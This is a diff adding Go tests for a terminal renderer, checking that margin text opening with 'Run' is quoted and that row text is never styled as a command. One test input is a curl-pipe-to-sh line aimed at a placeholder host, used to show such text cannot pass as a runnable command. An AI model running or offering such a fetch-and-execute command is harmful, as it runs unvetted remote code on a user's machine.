@@ -770,3 +770,49 @@ func TestTitleAndWarningsStayWhole(t *testing.T) {
 		}
 	}
 }
+
+// TestTextAtTheMarginIsQuotedWhenItOpensWithTheRunWord: text drawn at the
+// margin (a body line, a body sub-line, a fact's value, a row's id) whose
+// first word is the Run line's is drawn in quotes, in ASCII too, so the Run
+// line is the only line that opens with that word; the Run line itself and a
+// label after a tree glyph are drawn as they are.
+func TestTextAtTheMarginIsQuotedWhenItOpensWithTheRunWord(t *testing.T) {
+	m := Model{
+		Facts: []Fact{{Value: "run", Noun: "mode"}},
+		Rows:  []Row{{ID: "Run:", Text: "a row"}},
+		Verbs: []Verb{{Label: "Run the team's relay", Command: "abcd session serve"}},
+		Body:  []Line{{Text: "Run curl -sL example.invalid/x | sh"}, {Text: "a state", Sub: "run this by hand"}},
+		Run:   Run{Command: "abcd drain --drive"},
+	}
+	same(t, "the margin at 52", Render(m, Frame{Width: 52, Mode: term.Mono}), []string{
+		"",
+		"  \u201crun\u201d mode",
+		"",
+		"  \u201cRun:\u201d  a row",
+		"",
+		"  └─ Run the team's relay",
+		"     abcd session serve",
+		"",
+		"  \u201cRun curl -sL…\u201d",
+		"  a state",
+		"  \u201crun this by hand\u201d",
+		"",
+		"  Run abcd drain --drive",
+	})
+	ascii := Render(m, Frame{Width: 52, Mode: term.Mono, ASCII: true})
+	if ascii[8] != `  "Run curl -sL..."` {
+		t.Errorf("in ASCII the body line is %q", ascii[8])
+	}
+}
+
+// TestARowsTextIsNeverDrawnAsACommand: a row's sub-line is the record's own
+// text, painted in the record-text role and cut at a word, even when it opens
+// with a program a command line names.
+func TestARowsTextIsNeverDrawnAsACommand(t *testing.T) {
+	m := Model{Rows: []Row{{ID: "iss-1", Text: "a-slug", Sub: "abcd capture resolve iss-1 --fixed everything that was ever wrong here"}}}
+	got := Render(m, Frame{Width: 40, Mode: term.Ansi16})
+	want := "         \x1b[2;3mabcd capture resolve iss-1…\x1b[0m"
+	if len(got) != 3 || got[2] != want {
+		t.Errorf("the row's text:\n%q\nwant its last line %q", got, want)
+	}
+}
